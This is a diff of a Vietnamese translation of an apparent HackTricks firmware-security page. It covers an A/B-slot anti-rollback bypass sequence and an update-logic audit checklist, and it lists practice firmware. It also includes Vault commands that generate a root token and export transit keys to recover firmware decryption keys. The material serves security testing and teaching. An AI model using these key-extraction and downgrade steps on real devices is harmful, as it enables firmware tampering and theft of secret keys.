-Một số nhà cung cấp triển khai **ratchet** chống hạ cấp, nhưng chỉ trong logic *updater* (ví dụ: một routine UDS qua CAN, lệnh recovery hoặc OTA agent ở userspace). Nếu **bootloader** sau đó chỉ kiểm tra chữ ký/CRC của image và tin cậy bảng phân vùng hoặc metadata của slot, thì vẫn có thể bypass cơ chế bảo vệ rollback.<sup>[[7]](#references)</sup>
+Một số nhà cung cấp có triển khai **cơ chế tăng cấp chống hạ cấp**, nhưng chỉ trong logic của *trình cập nhật* (ví dụ: quy trình UDS qua CAN, lệnh khôi phục hoặc tác tử OTA ở không gian người dùng). Nếu sau đó **bootloader** chỉ kiểm tra chữ ký/CRC của ảnh và tin cậy bảng phân vùng hoặc siêu dữ liệu khe, thì vẫn có thể vượt qua cơ chế bảo vệ chống quay lui.<sup>[[7]](#references)</sup>
 
 Thiết kế yếu thường gặp:
 
-- Metadata firmware chứa cả bộ mô tả phiên bản và **security ratchet** / bộ đếm đơn điệu.
-- Updater so sánh ratchet của image với giá trị được lưu trong bộ nhớ bền vững và từ chối các image đã ký có phiên bản cũ hơn.
-- **Bootloader** không phân tích ratchet đó mà chỉ xác minh header, CRC và chữ ký trước khi khởi động slot đã chọn.
-- Việc kích hoạt slot được lưu riêng trong bảng phân vùng hoặc bộ đếm generation riêng cho từng slot và **không được ràng buộc bằng mật mã** với chính xác digest firmware đã được xác thực.
+- Siêu dữ liệu firmware chứa cả thông tin mô tả phiên bản lẫn **cơ chế tăng cấp bảo mật** / bộ đếm đơn điệu.
+- Trình cập nhật so sánh mức tăng cấp của ảnh với một giá trị được lưu trong bộ nhớ lưu trữ lâu dài và từ chối các ảnh đã ký cũ hơn.
+- Bootloader **không** phân tích cơ chế tăng cấp đó mà chỉ xác minh tiêu đề, CRC và chữ ký trước khi khởi động khe được chọn.
+- Việc kích hoạt khe được lưu riêng trong bảng phân vùng hoặc bộ đếm thế hệ theo từng khe và **không được ràng buộc bằng mật mã** với hàm băm chính xác của firmware đã được xác thực.
 
-Điều này tạo ra primitive **xác thực image này / khởi động image khác** trong các hệ thống dual-slot. Nếu kẻ tấn công có thể khiến updater đánh dấu slot B là mục tiêu khởi động tiếp theo bằng một image hiện hành đã ký, rồi ghi đè slot B trước khi khởi động lại, bootloader vẫn có thể khởi động image đã bị hạ cấp vì nó chỉ tin cậy metadata slot đã được commit.
+Điều này tạo ra khả năng **xác thực một ảnh / khởi động một ảnh khác** trong các hệ thống hai khe. Nếu kẻ tấn công có thể khiến trình cập nhật đánh dấu khe B làm mục tiêu khởi động tiếp theo bằng một ảnh đã ký hiện hành, rồi ghi đè khe B trước khi khởi động lại, bootloader vẫn có thể khởi động ảnh đã bị hạ cấp vì nó chỉ tin cậy siêu dữ liệu khe đã được ghi nhận.
 
-Mẫu lạm dụng thường gặp:
+Cách thức khai thác phổ biến:
 
-1. Tải firmware **hiện hành đã ký** lên slot thụ động rồi chạy routine xác thực/chuyển đổi thông thường để bố cục đánh dấu slot đó là slot hoạt động tiếp theo.
-2. **Chưa khởi động lại**. Trong cùng phiên, gọi lại routine chuẩn bị/xóa slot.
-3. Lợi dụng trạng thái khởi động cũ hoặc logic chọn slot cũ để updater xóa **cùng một slot vật lý** vừa được nâng lên.
-4. Ghi firmware **cũ hơn nhưng vẫn được ký** vào slot đó.
-5. Bỏ qua routine xác thực có áp dụng ratchet rồi khởi động lại trực tiếp.
-6. Bootloader chọn slot đã được nâng lên, chỉ xác minh chữ ký/tính toàn vẹn rồi khởi động image cũ.
+1. Tải firmware **hiện hành đã ký** lên khe không hoạt động rồi chạy quy trình xác thực/chuyển đổi thông thường để bố cục đánh dấu khe đó là khe hoạt động tiếp theo.
+2. **Chưa khởi động lại**. Trong cùng phiên, chạy lại quy trình chuẩn bị/xóa khe.
+3. Khai thác trạng thái khởi động cũ hoặc logic chọn khe cũ để trình cập nhật xóa **cùng một khe vật lý** vừa được đưa lên làm khe hoạt động.
+4. Ghi firmware **cũ hơn nhưng vẫn có chữ ký hợp lệ** vào khe đó.
+5. Bỏ qua quy trình xác thực áp dụng cơ chế tăng cấp rồi khởi động lại trực tiếp.
+6. Bootloader chọn khe vừa được đưa lên làm khe hoạt động, chỉ xác minh chữ ký/tính toàn vẹn rồi khởi động ảnh cũ.
 
-Những điểm cần tìm khi reverse các phần triển khai cập nhật A/B:
+Những điểm cần tìm khi phân tích ngược cách triển khai cập nhật A/B:
 
-- Việc chọn slot dựa trên **các cờ lúc khởi động** không được làm mới sau khi chuyển đổi thành công.
-- Routine kiểu `prepare_passive_slot()` xóa slot dựa trên trạng thái cũ thay vì **bố cục hiện được commit**.
-- Hàm kiểu `part_write_layout()` chỉ tăng **generation counter** / cờ active mà không lưu hash của image đã được xác thực.
-- Kiểm tra ratchet được triển khai trong userspace hoặc mã updater, nhưng **không có** trong ROM / bootloader / các giai đoạn secure boot.
-- Các routine xóa hoặc recovery để slot vẫn được đánh dấu là có thể khởi động, ngay cả sau khi nội dung của nó bị xóa và ghi lại.
+- Việc chọn khe được suy ra từ **các cờ tại thời điểm khởi động** nhưng không được làm mới sau khi chuyển đổi thành công.
+- Một quy trình kiểu `prepare_passive_slot()` xóa một khe dựa trên trạng thái cũ thay vì **bố cục đã được xác nhận hiện tại**.
+- Một hàm kiểu `part_write_layout()` chỉ tăng **bộ đếm thế hệ** / cờ hoạt động mà không lưu mã băm của ảnh đã được xác thực.
+- Các bước kiểm tra ratchet được triển khai trong không gian người dùng hoặc mã cập nhật, nhưng **không** được thực hiện trong ROM / bộ nạp khởi động / các giai đoạn khởi động an toàn.
+- Các quy trình xóa hoặc khôi phục vẫn đánh dấu khe là có thể khởi động ngay cả sau khi nội dung của nó đã bị xóa và ghi lại.
 
-### Checklist đánh giá logic cập nhật
+### <span class="translation-source-anchor" id="checklist-for-assessing-update-logic"></span>Danh sách kiểm tra để đánh giá logic cập nhật
 
-* Kênh truyền/xác thực của *update endpoint* có được bảo vệ đầy đủ không (TLS + xác thực)?
-* Thiết bị có so sánh **số phiên bản** hoặc **bộ đếm anti-rollback đơn điệu** trước khi flash không?
-* Image có được xác minh bên trong chuỗi secure boot không (ví dụ: chữ ký được kiểm tra bằng mã ROM)?
-* **Bootloader có áp dụng cùng ratchet như updater không**, hay chỉ kiểm tra chữ ký/CRC?
-* Metadata kích hoạt slot có được **ràng buộc với digest/phiên bản firmware đã xác thực** không, hay slot có thể bị sửa đổi sau khi được nâng lên?
-* Sau khi chuyển đổi slot thành công, thiết bị có buộc phải khởi động lại không, hay các routine cập nhật/xóa khác vẫn có thể được gọi trong cùng phiên?
-* Mã userland có thực hiện thêm các kiểm tra hợp lệ (ví dụ: sơ đồ phân vùng được phép, số model) không?
-* Các luồng cập nhật *một phần* hoặc *sao lưu* có dùng lại cùng logic xác thực không?
+* Quá trình truyền tải/xác thực của *điểm cuối cập nhật* có được bảo vệ đầy đủ (TLS + xác thực) không?
+* Thiết bị có so sánh **số phiên bản** hoặc **bộ đếm chống hạ cấp đơn điệu** trước khi flash không?
+* Ảnh có được xác minh trong chuỗi khởi động an toàn (ví dụ: chữ ký được mã ROM kiểm tra) không?
+* **Bộ nạp khởi động có thực thi cùng một ratchet** như trình cập nhật không, hay chỉ kiểm tra chữ ký/CRC?
+* Siêu dữ liệu kích hoạt khe có **được liên kết với bản tóm tắt/mã băm hoặc phiên bản của phần sụn đã xác thực** không, hay khe có thể bị chỉnh sửa sau khi được đưa vào sử dụng?
+* Sau khi chuyển khe thành công, thiết bị có bị buộc khởi động lại không, hay các quy trình cập nhật/xóa tiếp theo vẫn có thể được gọi trong cùng phiên?
+* Mã ở không gian người dùng có thực hiện thêm các bước kiểm tra tính hợp lệ (ví dụ: sơ đồ phân vùng được phép, số kiểu máy) không?
+* Các luồng cập nhật *từng phần* hoặc *sao lưu* có dùng lại cùng logic xác thực không?
 
-> 💡  Nếu thiếu bất kỳ điều nào ở trên, nền tảng có thể dễ bị tấn công rollback.
+> 💡  Nếu thiếu bất kỳ mục nào ở trên, nền tảng có khả năng dễ bị tấn công hạ cấp.
 
-## Firmware dễ bị tấn công để thực hành
+## <span class="translation-source-anchor" id="vulnerable-firmware-to-practice"></span>Phần sụn dễ bị tấn công để thực hành
 
-Để thực hành tìm lỗ hổng trong firmware, hãy bắt đầu với các dự án firmware dễ bị tấn công sau.
+Để thực hành tìm lỗ hổng trong phần sụn, hãy dùng các dự án phần sụn dễ bị tấn công sau đây làm điểm khởi đầu.
 
 - OWASP IoTGoat
   - [https://github.com/OWASP/IoTGoat](https://github.com/OWASP/IoTGoat)
-- Dự án firmware router dễ bị tấn công Damn Vulnerable Router
+- Dự án phần sụn bộ định tuyến dễ bị tấn công khét tiếng
   - [https://github.com/praetorian-code/DVRF](https://github.com/praetorian-code/DVRF)
-- Damn Vulnerable ARM Router (DVAR)
+- Bộ định tuyến ARM dễ bị tấn công (DVAR)
   - [https://blog.exploitlab.net/2018/01/dvar-damn-vulnerable-arm-router.html](https://blog.exploitlab.net/2018/01/dvar-damn-vulnerable-arm-router.html)
 - ARM-X
   - [https://github.com/therealsaumil/armx#downloads](https://github.com/therealsaumil/armx#downloads)
-- Azeria Labs VM 2.0
+- Máy ảo Azeria Labs 2.0
   - [https://azeria-labs.com/lab-vm-2-0/](https://azeria-labs.com/lab-vm-2-0/)
-- Damn Vulnerable IoT Device (DVID)
+- Thiết bị IoT dễ bị tấn công (DVID)
   - [https://github.com/Vulcainreo/DVID](https://github.com/Vulcainreo/DVID)
 
-## Khôi phục khóa giải mã firmware từ trạng thái KMS/Vault nhúng
+## <span class="translation-source-anchor" id="recovering-firmware-decryption-keys-from-embedded-kmsvault-state"></span>Khôi phục khóa giải mã phần sụn từ trạng thái KMS/Vault nhúng
 
-Khi một image cập nhật kết hợp metadata nhỏ ở dạng plaintext với một blob entropy cao có kích thước lớn, hãy phân tích sơ bộ container trước khi thử brute-force bất cứ thứ gì:<sup>[[1]](#references)</sup>
+Khi ảnh cập nhật kết hợp siêu dữ liệu văn bản thuần nhỏ với một khối dữ liệu entropy cao lớn, hãy phân tích sơ bộ vùng chứa trước khi thử vét cạn bất cứ thứ gì:<sup>[[1]](#references)</sup>
 
-- Dump header, offset và ranh giới dòng bằng `hexdump`, `xxd`, `strings -tx`, `base64 -d` và `binwalk -E`.
-- `Salted__` thường cho biết định dạng OpenSSL `enc`: 8 byte tiếp theo là salt, các byte còn lại là ciphertext.
-- Một trường Base64 giải mã chính xác thành `256` byte là dấu hiệu mạnh cho thấy đó là ciphertext RSA-2048 dùng để bọc mật khẩu firmware/khóa phiên ngẫu nhiên.
-- PGP material tách rời trong cùng file thường chỉ bảo vệ tính xác thực; đừng cho rằng đó là cơ chế bảo mật nội dung.
+- Xuất các header, độ lệch và ranh giới dòng bằng `hexdump`, `xxd`, `strings -tx`, `base64 -d` và `binwalk -E`.
+- `Salted__` thường cho biết định dạng `enc` của OpenSSL: 8 byte tiếp theo là salt và phần byte còn lại là văn bản mã hóa.
+- Một trường Base64 giải mã thành đúng `256` byte là dấu hiệu rõ ràng cho thấy bạn có thể đang xem một văn bản mã hóa RSA-2048 dùng để bọc mật khẩu/khóa phiên ngẫu nhiên của firmware.
+- Dữ liệu PGP tách rời trong cùng tệp thường chỉ bảo vệ tính xác thực; đừng cho rằng đó là cơ chế bảo mật tính bí mật.
 
-Nếu tìm kiếm khóa tĩnh (`grep`, `strings`, tìm PEM/PGP) không thành công, hãy reverse **luồng giải mã đang hoạt động** thay vì chỉ tìm khóa riêng:
+Nếu việc tìm khóa tĩnh (`grep`, `strings`, tìm kiếm PEM/PGP) không có kết quả, hãy đảo ngược **quy trình giải mã khi vận hành** thay vì chỉ tìm khóa riêng:
 
-- Decompile updater / binary quản lý rồi lần theo tiến trình: thành phần nào đọc blob đã mã hóa, helper/API nào mở bọc nó và tên khóa logic được yêu cầu là gì.
-- Tìm trong root filesystem đã trích xuất các trạng thái KMS (`vault/`, `transit/`, `pkcs11`, `keystore`, `sealed-secrets`), cùng các unit file và script init.
-- Xem plaintext `vault operator unseal ...`, khóa recovery, bootstrap token hoặc script tự động unseal KMS cục bộ tương đương với material khóa riêng.
+- Giải dịch ngược tệp nhị phân của trình cập nhật / quản lý và lần theo thành phần đọc blob đã mã hóa, helper/API nào mở bọc nó, cũng như tên khóa logic được yêu cầu.
+- Tìm kiếm trong hệ thống tệp gốc đã trích xuất để tìm trạng thái KMS (`vault/`, `transit/`, `pkcs11`, `keystore`, `sealed-secrets`), cùng các tệp unit và tập lệnh khởi tạo.
+- Coi lệnh rõ dạng `vault operator unseal ...`, khóa khôi phục, token bootstrap hoặc tập lệnh tự động mở niêm phong KMS cục bộ là tương đương với khóa riêng.
 
-Nếu appliance đi kèm binary Vault gốc và backend lưu trữ, thường sẽ dễ phát lại môi trường đó hơn là triển khai lại nội bộ của Vault:
+Nếu thiết bị có sẵn tệp nhị phân Vault gốc và backend lưu trữ, thường sẽ dễ tái tạo môi trường đó hơn là triển khai lại phần nội bộ của Vault:
 
 ```bash
 vault server -config=/tmp/vault.hcl
@@ -719,35 +719,35 @@ FINAL=$(vault operator generate-root -nonce="$NONCE" "<share3>" 2>&1 | sed 's/\x
 TOKEN=$(vault operator generate-root -decode="$(printf '%s\n' "$FINAL" | awk '/Root Token/ {print $3}')" -otp="$OTP")
 ```
 
-Với quyền root trên KMS đã clone:
+Khi đã có quyền root trên bản sao KMS:
 
-- Chỉ đặt transit keys ở chế độ có thể export trong bản clone cô lập: `vault write transit/keys/<name>/config exportable=true`
-- Export unwrap key: `vault read transit/export/encryption-key/<name>`
-- Thử RSA key đã khôi phục với đúng cặp padding/hash mà KMS sử dụng. Giải mã PKCS#1 v1.5 thất bại và giải mã OAEP mặc định thất bại **không** chứng minh key sai; nhiều luồng dùng Vault sử dụng OAEP với SHA-256, trong khi các thư viện phổ biến mặc định dùng SHA-1.
-- Nếu payload bắt đầu bằng `Salted__`, hãy tái tạo chính xác KDF OpenSSL của nhà cung cấp (`EVP_BytesToKey`, thường dùng MD5 trên các thiết bị đời cũ) trước khi thử giải mã AES-CBC.
+- Chỉ cho phép xuất khóa transit trong bản sao cô lập: `vault write transit/keys/<name>/config exportable=true`
+- Xuất khóa mở bọc: `vault read transit/export/encryption-key/<name>`
+- Thử khóa RSA khôi phục được với đúng cặp đệm/hash mà KMS sử dụng. Giải mã PKCS#1 v1.5 thất bại và giải mã OAEP mặc định thất bại **không** chứng minh khóa sai; nhiều luồng dựa trên Vault dùng OAEP với SHA-256, trong khi các thư viện phổ biến mặc định dùng SHA-1.
+- Nếu payload bắt đầu bằng `Salted__`, hãy tái tạo chính xác KDF OpenSSL của nhà sản xuất (`EVP_BytesToKey`, thường là MD5 trên các thiết bị đời cũ) trước khi thử giải mã AES-CBC.
 
-Điều này biến bài toán “firmware được mã hóa” thành một vấn đề tổng quát hơn: **khôi phục các operational key phía appliance, sau đó tái tạo chính xác các tham số unwrap + KDF ngoại tuyến**.
+Như vậy, vấn đề "firmware được mã hóa" trở thành một bài toán tổng quát hơn: **khôi phục các khóa vận hành phía thiết bị, rồi tái tạo chính xác các tham số mở bọc + KDF ngoại tuyến**.
 
-## Đào tạo và Chứng chỉ
+## <span class="translation-source-anchor" id="training-and-certifications"></span>Đào tạo và Chứng chỉ
 
 - [https://www.attify-store.com/products/offensive-iot-exploitation](https://www.attify-store.com/products/offensive-iot-exploitation)
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Bẻ khóa firmware bằng Claude: Kỹ năng cấp cao, quyền tự chủ cấp thấp](https://bishopfox.com/blog/cracking-firmware-with-claude-senior-level-skill-junior-level-autonomy)
+- [1] [Bẻ khóa firmware bằng Claude: Kỹ năng cấp cao, mức độ tự chủ cấp thấp](https://bishopfox.com/blog/cracking-firmware-with-claude-senior-level-skill-junior-level-autonomy)
 - [2] [Phương pháp kiểm thử bảo mật firmware](https://scriptingxss.gitbook.io/firmware-security-testing-methodology/)
-- [3] [Hack IoT thực tiễn: Hướng dẫn toàn diện về tấn công Internet of Things](https://www.amazon.co.uk/Practical-IoT-Hacking-F-Chantzis/dp/1718500904)
-- [4] [Khai thác zero-day trên phần cứng bị bỏ hoang – blog Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
-- [5] [Một thiết bị thông minh giá 20 USD đã giúp tôi truy cập vào nhà bạn như thế nào](https://bishopfox.com/blog/how-a-20-smart-device-gave-me-access-to-your-home)
-- [6] [Giờ bạn đã thấy mi: Giờ bạn đã bị pwn](https://labs.taszk.io/articles/post/nowyouseemi/)
-- [7] [Synacktiv - Khai thác Tesla Wall Connector qua cổng sạc - Phần 2: vượt qua cơ chế chống hạ cấp](https://www.synacktiv.com/en/publications/exploiting-the-tesla-wall-connector-from-its-charge-port-connector-part-2-bypassing)
-- [8] [Làm cho nó nhấp nháy: Khai thác Philips Hue Bridge qua mạng không dây](https://www.synacktiv.com/en/publications/make-it-blink-over-the-air-exploitation-of-the-philips-hue-bridge.html)
+- [3] [Thực hành hack IoT: Cẩm nang toàn diện về tấn công Internet vạn vật](https://www.amazon.co.uk/Practical-IoT-Hacking-F-Chantzis/dp/1718500904)
+- [4] [Khai thác lỗ hổng zero-day trên phần cứng bị bỏ mặc – blog Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
+- [5] [Một thiết bị thông minh giá 20 đô la đã giúp tôi truy cập vào nhà bạn như thế nào](https://bishopfox.com/blog/how-a-20-smart-device-gave-me-access-to-your-home)
+- [6] [Giờ bạn đã thấy tôi: Giờ bạn đã bị chiếm quyền](https://labs.taszk.io/articles/post/nowyouseemi/)
+- [7] [Synacktiv - Khai thác Tesla Wall Connector qua đầu nối cổng sạc - Phần 2: vượt qua cơ chế chống hạ cấp](https://www.synacktiv.com/en/publications/exploiting-the-tesla-wall-connector-from-its-charge-port-connector-part-2-bypassing)
+- [8] [Làm đèn nhấp nháy: Khai thác Philips Hue Bridge qua mạng không dây](https://www.synacktiv.com/en/publications/make-it-blink-over-the-air-exploitation-of-the-philips-hue-bridge.html)
 - [9] [ROOT Tesla OS trên QEMU Phần 1: Giải nén](https://cn0xroot.wordpress.com/2026/09/19/root-tesla-os-on-qemu-part-1-unpacking)
-- [10] [Tài liệu Linux kernel - dm-linear](https://docs.kernel.org/admin-guide/device-mapper/linear.html)
+- [10] [Tài liệu nhân Linux - dm-linear](https://docs.kernel.org/admin-guide/device-mapper/linear.html)
 - [11] [ROOT Tesla OS trên QEMU Phần 2: Gỡ lỗi và sửa lỗi](https://cn0xroot.wordpress.com/2026/09/20/root_tesla_os_on_qemu_part_2_debugging_fixing)
-- [12] [Mật khẩu BIOS Dell: Mã hóa XOR yếu cho phép khôi phục từ SPI Flash (CVE-2026-40639)](https://mdsec.co.uk/2026/07/dell-bios-passwords-weak-xor-encryption-allows-recovery-from-spi-flash-cve-2026-40639)
+- [12] [Mật khẩu BIOS Dell: Mã hóa XOR yếu cho phép khôi phục từ bộ nhớ flash SPI (CVE-2026-40639)](https://mdsec.co.uk/2026/07/dell-bios-passwords-weak-xor-encryption-allows-recovery-from-spi-flash-cve-2026-40639)
 - [13] [R3n5k1/dellpwn - Công cụ khôi phục mật khẩu BIOS Dell](https://github.com/R3n5k1/dellpwn)
-- [14] [VoidStar Security — Ôn lại kiến thức hack phần cứng Phần 2](https://voidstarsec.com/blog/brushing-up-part-2)
-- [15] [Chúng tôi đã hack ví phần cứng Cypherock như thế nào và vì sao: Toàn bộ câu chuyện](https://www.darknavy.org/blog/how_and_why_we_hacked_cypherock_hardware_wallet_the_full_story/)
+- [14] [VoidStar Security — Ôn lại kỹ thuật hack phần cứng, phần 2](https://voidstarsec.com/blog/brushing-up-part-2)
+- [15] [Cách thức và lý do chúng tôi hack ví phần cứng Cypherock: Toàn bộ câu chuyện](https://www.darknavy.org/blog/how_and_why_we_hacked_cypherock_hardware_wallet_the_full_story/)
 
 {{#include ../../banners/hacktricks-training.md}}
